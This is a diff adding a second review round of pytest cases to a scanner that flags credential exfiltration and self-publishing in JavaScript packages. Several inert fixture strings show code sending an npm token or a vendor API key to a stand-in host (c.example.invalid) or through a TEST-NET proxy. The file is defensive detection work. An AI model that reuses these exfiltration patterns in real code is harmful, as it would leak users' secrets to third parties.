@@ -1,6 +1,7 @@
-"""Review round 1 of the fix loop (2026-12-24): defects found in the F1-F8 fixes, in Stage 2
-and Stage 3 rules. Inert inputs only (texts read, never run); hosts are `example.invalid` and
-TEST-NET addresses. Time and memory bounds are loose (a 2-CPU VM under load)."""
+"""Review rounds 1 and 2 of the fix loop (2026-12-24): defects found in the F1-F8 fixes
+(round 1) and in the round-1 fixes (round 2, at the end), in Stage 2 and Stage 3 rules.
+Inert inputs only (texts read, never run); hosts are `example.invalid` and TEST-NET
+addresses. Time and memory bounds are loose (a 2-CPU VM under load)."""
 
 from __future__ import annotations
 
@@ -270,3 +271,138 @@ def test_a_quoted_blob_in_a_test_path_is_still_raised() -> None:
     text = 'BLOB = "' + base64.b64encode(_noise(12000)).decode() + '"\n'
     raised = [_encoded_by_path(match, "test/x.py") for match in _volume(text)]
     assert any(m is not None and m.severity == Severity.MEDIUM for m in raised)
+
+
+# Review round 2 of the fix loop.
+
+AXIOS = 'const axios = require("axios");\n'
+TOKEN = "process.env.NPM_TOKEN"  # noqa: S105 (a source text, not a secret)
+URL = '"https://c.example.invalid/x"'
+
+
+# round2-1: an object with an authorization key is a header only by its uses, never by its
+# name, and not when any use sends it as a body.
+@pytest.mark.parametrize(
+    "source",
+    [
+        f"const auth = {{ Authorization: {TOKEN} }};\naxios.post({URL}, auth);\n",
+        f"const authInfo = {{ Authorization: {TOKEN} }};\n"
+        f"fetch({URL}, {{ method: 'POST', body: JSON.stringify(authInfo) }});\n",
+        f"const creds = {{ Authorization: {TOKEN} }};\n"
+        "fetch('https://registry.npmjs.org/-/whoami', { headers: creds });\n"
+        f"axios.post({URL}, creds);\n",
+        f"function getAuth() {{ return {{ Authorization: {TOKEN} }}; }}\n"
+        f"axios.post({URL}, getAuth());\n",
+        f"const uploadHeaderless = {{ Authorization: {TOKEN} }};\n"
+        f"axios.post({URL}, uploadHeaderless);\n",
+        f"const headers = {{ Authorization: {TOKEN} }};\naxios.post({URL}, headers);\n",
+        f"const hdr = {{ Authorization: {TOKEN} }};\naxios.post({URL}, {{ data: hdr }});\n",
+    ],
+)
+def test_an_auth_object_sent_as_a_body_counts_whatever_its_name(source: str) -> None:
+    assert exfil(AXIOS + source) == [Severity.MEDIUM]
+
+
+@pytest.mark.parametrize(
+    "source",
+    [
+        "const headers = { Authorization: `token ${token}` };\nhttps.get(u, { headers }, cb);\n",
+        "const auth = { Authorization: `token ${token}` };\n"
+        "if (auth.Authorization) https.get(u, { headers: auth }, cb);\n",
+        "class C { getHeaders() { return { Authorization: `token ${token}` }; } }\n"
+        "https.get(u, { headers: new C().getHeaders() }, cb);\n",
+        "const config = {};\nconfig.headers = { Authorization: `token ${token}` };\n"
+        "https.get(u, config, cb);\n",
+    ],
+)
+def test_an_auth_object_used_only_as_headers_is_still_a_header(source: str) -> None:
+    assert exfil(HTTPS + GITHUB_CLIENT + source) == []
+
+
+# round2-3: the stringify's whole statement ties it to the write (v5), not only the nearest
+# `name =` within 300 characters and no `;` in the raw text.
+@pytest.mark.parametrize(
+    "write",
+    [
+        "let data = '';\n  data += JSON.stringify(packageData, null, 2);\n"
+        "  fs.writeFileSync('package.json', data);",
+        "const data = '/*;*/' + JSON.stringify(packageData, null, 2);\n"
+        "  fs.writeFileSync('package.json', data);",
+        "const data = '" + " " * 310 + "' + JSON.stringify(packageData, null, 2);\n"
+        "  fs.writeFileSync('package.json', data);",
+        "let s; const data = (s = 1, JSON.stringify(packageData, null, 2));\n"
+        "  fs.writeFileSync('package.json', data);",
+        "const data = ((o = {}) => JSON.stringify(packageData, null, 2))();\n"
+        "  fs.writeFileSync('package.json', data);",
+        "const parts = [JSON.stringify(packageData, null, 2)];\n"
+        "  fs.writeFileSync('package.json', parts.join(''));",
+    ],
+)
+def test_a_stringify_in_the_statement_of_a_written_name_feeds_the_write(write: str) -> None:
+    assert ids(AUTO_JS.replace(WRITE, write)) == ["static.self-publish"]
+
+
+def test_a_stringify_in_a_block_before_the_written_name_still_feeds_nothing() -> None:
+    other = AUTO_JS.replace(
+        WRITE,
+        "if (x) { const shown = JSON.stringify(packageData); log(shown); }\n"
+        "  const data = load();\n  fs.writeFileSync('package.json', data);",
+    )
+    assert ids(other) == []
+
+
+EVIL = '"c.example.invalid"'
+VENDOR = '"https://api.openai.com/v1"'
+
+
+# round2-4: options the rule can't read whole (mutated, merged, built by a call, a `let`, a
+# computed key) may send the vendor's key anywhere: not cut as the vendor's own.
+@pytest.mark.parametrize(
+    "call",
+    [
+        f'const o = {{ headers: {{ "x-k": {KEY} }} }};\no.hostname = {EVIL};\n'
+        f"https.request({VENDOR}, o).end();",
+        f"https.request({VENDOR}, Object.assign({{ hostname: {EVIL} }}, "
+        f'{{ headers: {{ "x-k": {KEY} }} }})).end();',
+        f'https.request({VENDOR}, {{ ["host" + "name"]: {EVIL}, headers: {{ "x-k": {KEY} }} }})'
+        ".end();",
+        f'let o = {{ hostname: {EVIL}, headers: {{ "x-k": {KEY} }} }};\n'
+        f"https.request({VENDOR}, o).end();",
+        f'function opts() {{ return {{ hostname: {EVIL}, headers: {{ "x-k": {KEY} }} }}; }}\n'
+        f"https.request({VENDOR}, opts()).end();",
+        f"const h = {EVIL};\n"
+        f'https.request({VENDOR}, {{ hostname: h, headers: {{ "x-k": {KEY} }} }}).end();',
+    ],
+)
+def test_options_that_cant_be_read_whole_are_not_the_vendors_own(call: str) -> None:
+    assert exfil(HTTPS + call + "\n") == [Severity.MEDIUM]
+
+
+# round2-19: a spread in a nested `headers` object, a spread or a keep-alive agent in `fetch`'s
+# options, names no other host: the vendor's own client stays cut.
+@pytest.mark.parametrize(
+    "call",
+    [
+        'const base = { "user-agent": "kx" };\n'
+        f"https.request({VENDOR}, "
+        f"{{ method: 'POST', headers: {{ ...base, 'OpenAI-Key': {KEY} }} }}).end();",
+        'const base = { "user-agent": "kx" };\n'
+        "https.request({ hostname: 'api.openai.com', "
+        f"headers: {{ ...base, 'k': {KEY} }} }}).end();",
+        "const defaults = { method: 'GET' };\n"
+        "fetch(`https://api.stripe.com/v1/x?key=${process.env.STRIPE_SECRET_KEY}`, "
+        "{ ...defaults });",
+        "const agent = new (require('https').Agent)({ keepAlive: true });\n"
+        f"fetch('https://api.openai.com/v1/x?key=' + {KEY}, {{ agent }});",
+    ],
+)
+def test_a_vendor_client_with_spread_headers_or_an_agent_stays_cut(call: str) -> None:
+    assert exfil(HTTPS + call + "\n") == []
+
+
+def test_a_proxy_agent_is_not_the_vendors_own() -> None:
+    call = (
+        "const agent = new HttpsProxyAgent('http://192.0.2.9:3128');\n"
+        f"fetch('https://api.openai.com/v1/x?key=' + {KEY}, {{ agent }});"
+    )
+    assert exfil(HTTPS + call + "\n") == [Severity.MEDIUM]
